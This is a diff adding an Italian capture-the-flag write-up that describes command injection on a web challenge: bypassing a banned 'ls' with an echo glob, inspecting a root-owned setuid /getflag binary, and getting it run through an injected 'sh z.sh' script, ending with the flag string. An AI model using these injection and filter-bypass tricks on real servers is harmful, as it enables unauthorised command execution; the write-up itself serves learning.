@@ -1,0 +1,44 @@
+Allo stesso modo di prima riesco a vedere la struttura interna del server, listandomi tutta la directory "/", dato che "ls" è bannato ho usato come payload (da encodare etc..)
+
+- "echo /* > ls_out.txt"
+
+Ottenendo:
+
+/TheSecondFlag.txt /bin /boot /dev /etc /flag.txt /getflag /home /lib /lib64 /media /mnt /opt /proc /root /run /sbin /srv /sys /tmp /usr /var
+
+
+So che devo eseguire /getflag ma /TheSecondFlag.txt è molto interessante, nel dubbio mi stampo cosa sono con:
+
+- echo "file nome_file > out.txt"
+
+Vedo che:
+
+- /getflag --> /getflag: setuid executable, regular file, no read permission
+
+- /TheSecondFlag.txt --> /TheSecondFlag.txt: regular file, no read permission
+
+Se riuscissi ad eseguire /getflag che è un setuid executable allora otterrei i permessi dell'owner del file. Con whoami scopro di essere l'utente "web", e tramite "stat -c '%U' /getflag" e "stat -c '%U' /TheSecondFlag.txt" scopro che l'owner di questi file è l'utente "root"
+
+Ora tramite "stat /getflag > stats.txt && stat /TheSecondFlag.txt >> stats.txt" mi stampo alcune info su questi due file:
+
+  File: /getflag
+  Size: 16744     	Blocks: 40         IO Block: 4096   regular file
+Device: 36h/54d	Inode: 11046739    Links: 1
+Access: (4711/-rws--x--x)  Uid: (    0/    root)   Gid: (    0/    root)
+Access: 2024-03-26 10:01:15.000000000 +0000
+Modify: 2024-03-26 10:01:15.000000000 +0000
+Change: 2026-04-23 15:21:15.898620565 +0000
+ Birth: -
+  File: /TheSecondFlag.txt
+  Size: 23        	Blocks: 8          IO Block: 4096   regular file
+Device: 36h/54d	Inode: 11046737    Links: 1
+Access: (0700/-rwx------)  Uid: (    0/    root)   Gid: (    0/    root)
+Access: 2024-03-26 10:01:15.000000000 +0000
+Modify: 2024-03-26 10:01:15.000000000 +0000
+Change: 2026-04-23 15:21:15.898620565 +0000
+ Birth: -
+
+ ==============
+ Ho palesemente overreactato perchè bastava mettere "/getflag > flag_out.txt" in un file eseguibile "z.sh" in modo da averlo come ultimo argomento, e come comando da testare "sh z.sh" in modo che provasse a eseguire z.sh per testare il file e mi desse la flag.
+
+ CCIT{N0t_enOugh_Quot3s}
